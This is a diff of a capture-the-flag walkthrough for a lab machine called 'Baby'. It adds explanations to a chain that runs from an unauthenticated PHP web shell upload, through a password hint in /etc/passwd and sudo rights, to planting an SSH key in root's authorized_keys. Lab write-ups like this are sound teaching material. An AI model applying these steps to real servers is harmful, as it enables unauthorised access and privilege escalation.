@@ -6,9 +6,12 @@
 | Machine | Baby |
 | Difficulty | Easy |
 | Services | `22/tcp` OpenSSH 8.4p1, `80/tcp` Apache 2.4.62, PHP 8.3.19 |
+| Vulnerability | Unauthenticated upload in a custom PHP file manager (CWE-306, CWE-434), no CVE |
 | Date | 2026-11-30 |
 
 Port 80 runs a PHP file manager that takes uploads with no login. Drop a web shell in there, and we're in as `www-data`. In `/etc/passwd`, the GECOS field of `aaa` gives away the shared password: `root`. It works for `aaa`, `bbb`, and `ccc`. `ccc` can run `/opt/ccc.sh` as root without a password, and that script copies a public key we control into root's `authorized_keys`. After that, root is one SSH command away.
+
+There is no CVE for this box. The file manager is custom, so the weaknesses are the missing login, the missing upload check, and the password hint in `/etc/passwd`.
 
 ```mermaid
 flowchart LR
@@ -50,13 +53,13 @@ Set-Cookie: _sfm_xsrf=823ac2272c505dafcc6a857c4a8f7a2f
 Content-Type: text/html; charset=UTF-8
 ```
 
-`_sfm_xsrf` is the anti-CSRF token of Simple PHP File Manager (John Campbell, MIT). The page opens with no login.
+`-sI` makes curl send a HEAD request, so only the headers come back. `_sfm_xsrf` is the anti-CSRF token of Simple PHP File Manager (John Campbell, MIT). The page opens with no login.
 
 <img src="ui-web.png" alt="Simple PHP File Manager page at 192.168.1.12" width="100%">
 
 ## 2. Web shell as www-data
 
-The manager accepts a PHP file, and Apache runs it. Save this as `webshell.php`:
+The manager accepts a PHP file, and Apache runs it. The upload form posts `do=upload` and puts the file in `file_data`, and the page carries the XSRF token itself, so a browser upload is enough for this step. Save this as `webshell.php`:
 
 ```php
 <?php
@@ -123,7 +126,7 @@ GECOS is the free-form fifth field. In `aaa` it holds `pa**wd -> root`, which re
 
 <img src="passwd-hint.png" alt="Web shell reply showing /etc/passwd with the aaa hint" width="100%">
 
-From inside the box, the local path to root is dead. `sudo` can't even ask for a password without a terminal, the SUID programs are just the ones Debian ships with, and `www-data` can only write two files, both in the web folder.
+Before leaving the shell, check the local paths that usually lead to root: sudo rights, SUID binaries, writable files, and anything root runs on a timer. The first three are dead here. `sudo` can't even ask for a password without a terminal, the SUID programs are just the ones Debian ships with, and `www-data` can only write two files, both in the web folder.
 
 ```bash
 ┌──(nothspec㉿Nothspec)-[~]
@@ -154,7 +157,7 @@ sudo: a password is required
 /var/www/html/index.php
 ```
 
-Two things point at the next step:
+The `grep -v` drops `/proc`, `/sys`, and `/dev`; those mounts are writable by design and only add noise. Nothing outside the web folder is writable, so the next question is what root leaves exposed on purpose. Two things point at the next step:
 
 ```bash
 ┌──(nothspec㉿Nothspec)-[~]
@@ -221,6 +224,8 @@ aaa@Baby:~$ id
 uid=1001(aaa) gid=1001(aaa) groups=1001(aaa)
 ```
 
+Run `sudo -l` on each account and the rules line up like this.
+
 | User | Password | sudo rights |
 | --- | --- | --- |
 | `aaa` | `root` | `(ALL) NOPASSWD: /usr/bin/wc` |
@@ -261,6 +266,8 @@ Make a keypair first. The private key stays with `ccc`; the public key is what g
 ccc@Baby:~$ mkdir -p ~/.ssh
 ccc@Baby:~$ ssh-keygen -t rsa -b 2048 -N "" -f ~/.ssh/id_rsa
 ```
+
+`-N ""` sets an empty passphrase so the key works without a prompt, and `-f` writes it to the path the script reads.
 
 Run it again:
 
